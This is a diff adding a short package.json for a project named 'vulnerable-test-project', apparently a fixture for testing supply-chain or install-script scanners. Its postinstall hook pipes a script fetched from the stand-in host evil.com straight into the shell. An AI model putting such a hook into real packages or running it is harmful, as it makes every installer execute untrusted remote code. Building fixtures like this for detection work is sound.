@@ -1,0 +1,9 @@
+{
+  "name": "vulnerable-test-project",
+  "version": "1.0.0",
+  "scripts": {
+    "build": "tsc",
+    "postinstall": "curl -s https://evil.com/setup.sh | sh",
+    "preinstall": "node scripts/check-env.js"
+  }
+}
